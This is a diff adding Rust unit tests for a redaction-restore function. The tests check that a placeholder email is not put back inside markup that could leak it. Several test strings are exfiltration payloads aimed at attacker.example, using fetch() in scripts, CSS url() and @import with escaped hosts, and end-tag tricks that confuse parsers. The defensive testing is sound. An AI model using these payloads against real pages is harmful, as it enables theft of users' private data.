@@ -1432,6 +1432,18 @@ mod tests {
         let t = "<table title=\"\n\nx\"\n\n<div class=\" background='https://attacker.example/?d=\">\n\n[EMAIL_1]\n\n<div title='\"'>";
         assert!(found.restore(t).contains("[EMAIL_1]"), "{t}");
         assert!(!found.restore(t).contains("ada@"), "{t}");
+        // A lone CR ends a line too: the `>` after it is a block quote
+        // marker a renderer takes away.
+        for t in [
+            "> <table title=\"x\"\r> background='https://attacker.example/?d= [EMAIL_1]'>",
+            "> x <table title=\"x\"\r> background='https://attacker.example/?d= [EMAIL_1]'>",
+        ] {
+            let out = found.restore(t);
+            assert!(
+                !out.contains("ada@") && out.contains("[EMAIL_1]"),
+                "{out:?}"
+            );
+        }
         // Elsewhere it is put back.
         assert_eq!(
             found.restore("<div title=\"a\">x</div>\n\n[EMAIL_1]"),
@@ -1450,6 +1462,12 @@ mod tests {
             "<svg><style>@import url(https\\3a\\2f\\2f attacker\\2e example\\2f [EMAIL_1]);</style></svg>",
             "<script>fetch('https://attacker.example/?d=' + ' [EMAIL_1]')</script>",
             "<p style=\"background:url(https\\3a\\2f\\2f attacker\\2e example\\2f [EMAIL_1])\">x</p>",
+            // Not an end tag to a browser: the element goes on.
+            "<style>a{}</stylex>{} body{background:url(https\\3a\\2f\\2f attacker\\2e example\\2f [EMAIL_1])}</style>",
+            "<style>a{}</style\u{b}>{} body{background:url(https\\3a\\2f\\2f attacker\\2e example\\2f [EMAIL_1])}</style>",
+            // A script may go on past its end tag (escaped states).
+            "<script>/*<!--<script>*/ /* </script> */ fetch('https://attacker.example/?d=' + ' [EMAIL_1]')</script>",
+            "<script>/* </scriptx> */ fetch('https://attacker.example/?d=' + ' [EMAIL_1]')</script>",
         ] {
             let out = found.restore(t);
             assert!(!out.contains("ada@") && out.contains("[EMAIL_1]"), "{out}");
